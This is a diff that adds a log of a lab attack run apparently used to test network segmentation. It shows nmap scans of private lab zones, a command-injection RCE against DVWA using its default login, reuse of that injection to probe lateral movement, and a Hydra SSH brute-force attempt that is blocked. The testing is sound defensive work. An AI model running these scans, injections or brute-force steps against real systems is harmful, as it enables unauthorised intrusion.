@@ -1,0 +1,229 @@
+Kill chain run against T=t2 (segmented) — started 2026-08-20T14:36:11Z
+
+===================================================================
+  STEP 1/4 — RECON (nmap from attacker, external position)
+===================================================================
+$ nmap -Pn -T4 --top-ports 20 172.20.1.10 172.20.1.11 172.20.1.12 (public zone)
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-08-20 14:36 UTC
+Nmap scan report for 172.20.1.10
+Host is up (0.000067s latency).
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   open     http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap scan report for 172.20.1.11
+Host is up.
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   filtered http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap scan report for 172.20.1.12
+Host is up.
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   filtered http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap done: 3 IP addresses (3 hosts up) scanned in 1.89 seconds
+
+$ nmap -Pn -T4 --top-ports 20 172.20.2.11 172.20.2.12 172.20.3.10 172.20.4.10 (app/admin/vpn zones — should be far less visible from here)
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-08-20 14:36 UTC
+Nmap scan report for 172.20.2.11
+Host is up.
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   filtered http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap scan report for 172.20.2.12
+Host is up.
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   filtered http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap scan report for 172.20.3.10
+Host is up.
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   filtered http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap scan report for 172.20.4.10
+Host is up.
+
+PORT     STATE    SERVICE
+21/tcp   filtered ftp
+22/tcp   filtered ssh
+23/tcp   filtered telnet
+25/tcp   filtered smtp
+53/tcp   filtered domain
+80/tcp   filtered http
+110/tcp  filtered pop3
+111/tcp  filtered rpcbind
+135/tcp  filtered msrpc
+139/tcp  filtered netbios-ssn
+143/tcp  filtered imap
+443/tcp  filtered https
+445/tcp  filtered microsoft-ds
+993/tcp  filtered imaps
+995/tcp  filtered pop3s
+1723/tcp filtered pptp
+3306/tcp filtered mysql
+3389/tcp filtered ms-wbt-server
+5900/tcp filtered vnc
+8080/tcp filtered http-proxy
+
+Nmap done: 4 IP addresses (4 hosts up) scanned in 9.10 seconds
+
+===================================================================
+  STEP 2-3/4 — WEB EXPLOITATION (real DVWA RCE) + LATERAL MOVEMENT PROBE
+===================================================================
+--- [1/4] login as admin/password (DVWA's own published default creds — this is the app's credential, not the lab's, see docs/target-app-choice.md) ---
+login: http_code=302
+--- [2/4] force security level to 'low' (this lab measures segmentation/hardening, not DVWA's own optional app-layer filters) ---
+set security=low: http_code=302
+--- [3/4] proof-of-exec via vulnerabilities/exec/ command injection ---
+exploit POST: http_code=200
+response body (command output, extracted from the page's <pre> block):
+		<pre>RCE_PROOF_START
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+18cb33562fd2
+www-data
+RCE_PROOF_END
+</pre>
+
+--- [4/4] reusing the SAME exploit for a lateral-movement / DB-bypass connectivity probe ---
+lateral-movement POST: http_code=200
+response body (this is the ground truth: what dvwa-app's own OS could actually reach):
+		<pre>LATMOVE_DBBYPASS_START
+APPDB_3306_BLOCKED
+LATMOVE_BASTION_START
+BASTION_22_BLOCKED
+LATMOVE_END
+</pre>
+
+===================================================================
+  STEP 4/4 — ADMIN BRUTE-FORCE (attacker -> admin-bastion:22, external position)
+===================================================================
+$ hydra -L admin_users.txt -P admin_passwords.txt -t 4 ssh://172.20.3.10 (60s bound)
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-08-20 14:36:29
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 6 login tries (l:1/p:6), ~2 tries per task
+[DATA] attacking ssh://172.20.3.10:22/
+[ERROR] could not connect to ssh://172.20.3.10:22 - Timeout connecting to 172.20.3.10
+hydra exit code: 255
+
+Kill chain run against T=t2 (segmented) — finished 2026-08-20T14:37:01Z
+Evidence written to: /home/claude/infra-segmentation-lab/evidence/segmented/kill_chain
